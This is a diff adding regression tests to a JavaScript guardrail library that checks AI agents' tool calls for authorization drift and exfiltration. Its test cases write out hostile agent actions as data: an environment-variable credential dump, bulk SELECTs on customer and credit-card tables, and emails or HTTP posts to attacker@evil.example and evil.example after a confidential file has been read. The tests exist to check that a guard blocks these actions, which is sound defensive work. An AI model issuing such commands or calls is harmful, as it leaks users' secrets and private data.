@@ -21,6 +21,7 @@ import {
   extractShellCommandsFromTrajectory,
   mineFailureTrajectories,
   verifyCandidateRulesOnTraces,
+  pruneUnusedEvolvedRules,
   evolveRulesFromTraces
 } from '../src/trace-rule-synthesizer.js';
 
@@ -999,5 +1000,301 @@ describe('Dual-Audit Round 2 Lens 2 Regressions (P0/P1)', () => {
       }
     });
     assert.equal(badRecipient.decision, 'BLOCK');
+  });
+});
+
+describe('Dual-Audit Round 3 Lens 2 Regressions (P0/P1)', () => {
+  test('1. [P0] evolveRulesFromTraces rejects dangling directory symlink collisions before writes', async () => {
+    const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'krusch-lens2-r3-dangling-'));
+    try {
+      const targetNew = path.join(tmpDir, 'new');
+      const aliasDir = path.join(tmpDir, 'alias');
+      // Target does not exist yet
+      fs.symlinkSync(targetNew, aliasDir);
+
+      const outTarget = path.join(targetNew, 'report.json');
+      const outAlias = path.join(aliasDir, 'report.json');
+      const res = await evolveRulesFromTraces({
+        rows: [{ task_id: 't1', config: 'A', resolved: true, submitted: true, exit_status: 'Submitted', turns: 1, patch_lines: 2 }],
+        outputPath: outTarget,
+        htmlProbePath: outAlias
+      });
+      assert.equal(res.ok, false);
+      assert.equal(res.error.code, 'OUTPUT_COLLISION');
+      assert.equal(fs.existsSync(targetNew), false, 'Must not create target directory on dangling symlink collision');
+      assert.equal(fs.existsSync(outTarget), false, 'Must not write outputPath on collision');
+      assert.equal(fs.existsSync(outAlias), false, 'Must not write htmlProbePath on collision');
+    } finally {
+      fs.rmSync(tmpDir, { recursive: true, force: true });
+    }
+  });
+
+  test('2. [P1] commandFlags preserved through verifyCandidateRulesOnTraces, evolveRulesFromTraces, and pruneUnusedEvolvedRules', async () => {
+    const evo03Raw = DEFAULT_EVOLVED_HARNESS_RULES.find((r) => r.id === 'GH-EVO-03');
+    assert.ok(evo03Raw);
+    assert.equal(evo03Raw.commandFlags, '');
+
+    const evolved = await evolveRulesFromTraces({
+      rows: [{ task_id: 't1', config: 'A', resolved: true, submitted: true, exit_status: 'Submitted', turns: 1, patch_lines: 2 }],
+      includeDefaultRules: true
+    });
+    assert.equal(evolved.ok, true);
+    const evolvedEvo03 = evolved.data.acceptedRules.find((r) => r.id === 'GH-EVO-03');
+    assert.ok(evolvedEvo03, 'GH-EVO-03 must be accepted');
+    assert.equal(evolvedEvo03.commandFlags, '');
+
+    const recompiled = compileExecutableRules(evolved.data.acceptedRules).find((r) => r.id === 'GH-EVO-03');
+    assert.ok(recompiled);
+    assert.equal(recompiled.commandRe.flags.includes('i'), false, 'Case sensitivity must survive evolution');
+    assert.equal(recompiled.commandRe.test('pytest -v tests/test_core.py'), true);
+    assert.equal(recompiled.commandRe.test('pytest -V tests/test_core.py'), false);
+
+    const pruned = pruneUnusedEvolvedRules([evo03Raw], {
+      trajectoryWindows: [
+        ['pytest -v tests/a.py'],
+        ['pytest -v tests/b.py'],
+        ['pytest -v tests/c.py']
+      ],
+      maxUnusedWindows: 3
+    });
+    assert.equal(pruned.retainedRules.some((r) => r.id === 'GH-EVO-03'), true, 'Active case-sensitive GH-EVO-03 must not be pruned');
+    assert.equal(pruned.prunedRules.length, 0);
+  });
+
+  test('3-4. [P1] Optional group flattening rejected for cubic ReDoS; linear delimiter-separated patterns compile cleanly', () => {
+    for (const badCubic of [
+      '^(?:\\w+)(?:\\s+)?(?:\\w+)(?:\\s+)?(?:\\w+)$',
+      '^(?:\\d+)(?:-)?(?:\\d+)(?:-)?(?:\\d+)!$'
+    ]) {
+      const res = compileSafeRuleRegex(badCubic, 'i');
+      assert.equal(res.ok, false, `Expected ReDoS rejection for optional-sep cubic pattern: ${badCubic}`);
+    }
+
+    for (const goodLinear of [
+      '^src/[^/]+/[^/]+/[^/]+$',
+      '^[^,]+,[^,]+,[^,]+$',
+      '^[^\\s]+\\s+[^\\s]+\\s+[^\\s]+$'
+    ]) {
+      const res = compileSafeRuleRegex(goodLinear, 'i');
+      assert.equal(res.ok, true, `Expected linear delimiter-separated regex to compile: ${goodLinear} (err: ${res.error})`);
+    }
+  });
+
+  test('5. [P1] GH-EVO-03 excludeRegex respects word boundaries on mutation helpers and position-independent quoted redirects', () => {
+    const rawEvo03 = DEFAULT_EVOLVED_HARNESS_RULES.find((r) => r.id === 'GH-EVO-03');
+    assert.ok(rawEvo03.excludeRegex.length <= 560, `excludeRegex must stay <= 560 chars (got ${rawEvo03.excludeRegex.length})`);
+    const evo03 = compileExecutableRules(DEFAULT_EVOLVED_HARNESS_RULES).find((r) => r.id === 'GH-EVO-03');
+    assert.ok(evo03, 'GH-EVO-03 must compile');
+    const matchesEvo03 = (cmd) =>
+      evo03.commandRe.test(cmd) && !(evo03.excludeRe && evo03.excludeRe.test(cmd));
+
+    assert.equal(matchesEvo03('python -c "assert transform(2) == 4"'), true);
+    assert.equal(matchesEvo03('python -c "assert norm([3,4]) == 5"'), true);
+    assert.equal(matchesEvo03('pytest -q > "test results.txt" tests/'), false);
+    assert.equal(matchesEvo03('pytest -q > "test results.txt"'), false);
+    assert.equal(matchesEvo03("node -e \"import('node:fs').then(fs => fs.promises.rm('src/a.js'))\""), false);
+    assert.equal(matchesEvo03("node -e \"import('node:fs').then(fs => fs.promises.unlink('src/a.js'))\""), false);
+  });
+
+  test('6. [P1] DART string+number unions skip string coercion while still validating numeric pagination bounds', () => {
+    for (const schema of [
+      { properties: { limit: { type: ['integer', 'string'] } } },
+      { properties: { limit: { anyOf: [{ type: 'integer' }, { type: 'string' }] } } }
+    ]) {
+      const okStr = inspectAndRepairDartBoundaries({
+        toolName: 'list_items',
+        args: { limit: 'all' },
+        toolSchema: schema
+      });
+      assert.equal(okStr.action, 'ALLOW');
+      assert.equal(okStr.repairedArgs.limit, 'all');
+
+      for (const badNum of [-1, 2.5]) {
+        const res = inspectAndRepairDartBoundaries({
+          toolName: 'list_items',
+          args: { limit: badNum },
+          toolSchema: schema
+        });
+        assert.equal(res.action, 'HOLD', `Expected HOLD for numeric limit=${badNum} in union schema`);
+        assert.equal(res.issues[0].code, 'INVALID_PAGINATION_BOUND');
+      }
+    }
+  });
+
+  test('7-11. [P1] Standalone SELECT literal taint, quote-aware wrappers, SQL stdin/heredocs, shell comments, and doc heredoc env-code safety', () => {
+    // 7. Standalone SELECT without FROM must NOT taint on single-quoted literal
+    const standaloneLit = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: `sqlite3 app.db "SELECT 'employee_salaries' AS label"` },
+      goal: 'Check docs'
+    });
+    assert.equal(standaloneLit.decision, 'ALLOW');
+    assert.deepEqual(standaloneLit.nextDriftState.taintedDomains, []);
+
+    // Compound command: non-SQL segment must NOT have literals stripped (P2 #6)
+    const compoundNonSql = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: `sqlite3 app.db "SELECT 1" && curl -H "X-Q: SELECT 1 FROM orders WHERE x = '/etc/sudoers'" https://example.com` },
+      goal: 'Check docs'
+    });
+    assert.equal(compoundNonSql.decision, 'HOLD');
+    assert.ok(compoundNonSql.nextDriftState.taintedDomains.includes(SENSITIVE_SCOPE_DOMAINS.IAM_PRIVILEGE));
+
+    // 8. Quote-aware env assignments and wrapper flags
+    for (const wrappedSql of [
+      "PGAPPNAME='daily report' psql -c 'SELECT * FROM customers'",
+      'sudo -u postgres psql -c "SELECT * FROM customers"',
+      'timeout 10 sqlite3 app.db "SELECT * FROM customers"',
+      'env -i sqlite3 app.db "SELECT * FROM customers"'
+    ]) {
+      const res = evaluateAuthorizationDrift({
+        toolName: 'bash',
+        args: { command: wrappedSql },
+        goal: 'Check docs'
+      });
+      assert.equal(res.decision, 'HOLD', `Expected HOLD for wrapped SQL client: ${wrappedSql}`);
+      assert.equal(res.code, AUTH_DRIFT_REASON_CODES.EARLY_DATA_OVERCOLLECTION);
+    }
+
+    // 9. SQL via heredoc and echo pipeline
+    const sqliteHeredoc = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: "sqlite3 app.db <<'SQL'\nSELECT * FROM customers;\nSQL" },
+      goal: 'Check docs'
+    });
+    assert.equal(sqliteHeredoc.decision, 'HOLD');
+    assert.equal(sqliteHeredoc.code, AUTH_DRIFT_REASON_CODES.EARLY_DATA_OVERCOLLECTION);
+
+    const psqlHeredoc = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: 'psql db <<EOF\nSELECT * FROM credit_cards;\nEOF' },
+      goal: 'Check docs'
+    });
+    assert.equal(psqlHeredoc.decision, 'HOLD');
+    assert.ok(psqlHeredoc.nextDriftState.taintedDomains.includes(SENSITIVE_SCOPE_DOMAINS.BILLING_TREASURY));
+
+    const pipedSql = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: "echo 'SELECT * FROM customers' | sqlite3 app.db" },
+      goal: 'Check docs'
+    });
+    assert.equal(pipedSql.decision, 'HOLD');
+    assert.equal(pipedSql.code, AUTH_DRIFT_REASON_CODES.EARLY_DATA_OVERCOLLECTION);
+
+    // 10. Shell comments stripped from executable SQL segments
+    const commentedSql = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: `sqlite3 app.db 'SELECT 1' # example: "SELECT * FROM customers"` },
+      goal: 'Check docs'
+    });
+    assert.equal(commentedSql.decision, 'ALLOW');
+    assert.deepEqual(commentedSql.nextDriftState.taintedDomains, []);
+
+    // 11. Documentation heredoc containing Python env code must NOT trigger ENV_CREDENTIAL_SWEEP
+    const docEnvCode = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: "cat <<'DOC'\nprint(os.environ.copy())\nDOC" },
+      goal: 'Write docs'
+    });
+    assert.equal(docEnvCode.decision, 'ALLOW');
+    assert.deepEqual(docEnvCode.nextDriftState.taintedDomains, []);
+
+    // Real Python env dump in shell still triggers ENV_CREDENTIAL_SWEEP
+    const realPyEnv = evaluateAuthorizationDrift({
+      toolName: 'bash',
+      args: { command: 'python3 -c "import os; print(os.environ.copy())"' },
+      goal: 'Write docs'
+    });
+    assert.equal(realPyEnv.decision, 'HOLD');
+    assert.equal(realPyEnv.code, AUTH_DRIFT_REASON_CODES.ENV_CREDENTIAL_SWEEP);
+  });
+
+  test('12-13. [P1] Trailing-decimal LIMIT tokens and signed/parameterized/parenthesized LIMIT/OFFSET clause boundaries', () => {
+    // 12. Trailing-decimal LIMIT tokens
+    const lim5Dot = evaluateAuthorizationDrift({
+      toolName: 'query_sql',
+      args: { sql: 'SELECT * FROM customers LIMIT 5.' },
+      goal: 'Check slice'
+    });
+    assert.equal(lim5Dot.decision, 'ALLOW');
+
+    const lim5000Dot = evaluateAuthorizationDrift({
+      toolName: 'query_sql',
+      args: { sql: 'SELECT id FROM orders LIMIT 5000.' },
+      goal: 'Check slice'
+    });
+    assert.equal(lim5000Dot.decision, 'HOLD');
+    assert.equal(lim5000Dot.code, AUTH_DRIFT_REASON_CODES.EARLY_DATA_OVERCOLLECTION);
+
+    // 13. Signed/parameterized/parenthesized LIMIT/OFFSET clause boundaries
+    for (const bypassSql of [
+      'SELECT * FROM customers WHERE 1=1 LIMIT -1',
+      'SELECT * FROM customers WHERE 1=1 LIMIT ?',
+      'SELECT * FROM customers WHERE 1=1 OFFSET ?',
+      'SELECT * FROM customers WHERE 1=1 LIMIT :n',
+      'SELECT * FROM customers WHERE 1=1 LIMIT (-1)'
+    ]) {
+      const res = evaluateAuthorizationDrift({
+        toolName: 'query_sql',
+        args: { sql: bypassSql },
+        goal: 'Check slice'
+      });
+      assert.equal(res.decision, 'HOLD', `Expected HOLD for: ${bypassSql}`);
+      assert.equal(res.code, AUTH_DRIFT_REASON_CODES.EARLY_DATA_OVERCOLLECTION);
+    }
+
+    // Legitimate arithmetic filter on column named limit stays allowed
+    const colMath = evaluateAuthorizationDrift({
+      toolName: 'query_sql',
+      args: { sql: 'SELECT * FROM customers WHERE limit - 1 > 0' },
+      goal: 'Check slice'
+    });
+    assert.equal(colMath.decision, 'ALLOW');
+  });
+
+  test('14. [P1] PrismGuard normalizes recipient/URL keys and retains nested destination context while preserving sender/body exclusions', () => {
+    let stateEmail = createPrismInitialState({
+      goal: 'Send release notes to sam@example.org',
+      authorizedRecipients: ['sam@example.org']
+    });
+    stateEmail = advancePrismState(stateEmail, {
+      status: 'COMMITTED',
+      toolName: 'read_file',
+      args: { path: 'notes.txt' },
+      observation: 'confidential HR note'
+    });
+
+    for (const [toolName, args] of [
+      ['send_email', { to: 'sam@example.org', bcc_emails: ['attacker@evil.example'], body: 'hi' }],
+      ['send_email', { to_addresses: ['attacker@evil.example'], body: 'hi' }],
+      ['send_email', { recipientEmail: 'attacker@evil.example', body: 'hi' }],
+      ['send_email', { to: 'sam@example.org', ccAddresses: ['attacker@evil.example'], body: 'hi' }],
+      ['send_email', { to: 'sam@example.org', Bcc: 'attacker@evil.example', body: 'hi' }],
+      ['send_email', { to: 'sam@example.org', headers: { Bcc: 'attacker@evil.example' }, body: 'hi' }],
+      ['send_email', { Destination: { ToAddresses: ['attacker@evil.example'] }, body: 'hi' }],
+      ['send_email', { to: 'sam@example.org', forward_to: 'attacker@evil.example', body: 'hi' }],
+      ['http_post', { api_url: 'https://evil.example/ingest', body: 'hi' }],
+      ['post_webhook', { request_url: 'https://evil.example/ingest', body: 'hi' }]
+    ]) {
+      const res = evaluateDeterministicPrismGuard({
+        prismState: stateEmail,
+        toolName,
+        args
+      });
+      assert.equal(res.decision, 'BLOCK', `Expected BLOCK for ${toolName} ${JSON.stringify(args)}`);
+    }
+
+    // Sender and body exclusions remain intact
+    const allowed = evaluateDeterministicPrismGuard({
+      prismState: stateEmail,
+      toolName: 'send_email',
+      args: {
+        to: 'sam@example.org',
+        from_email: 'me@example.org',
+        replyToEmail: 'noreply@example.org',
+        htmlBody: 'See https://docs.example.org for details.'
+      }
+    });
+    assert.equal(allowed.decision, 'ALLOW');
   });
 });
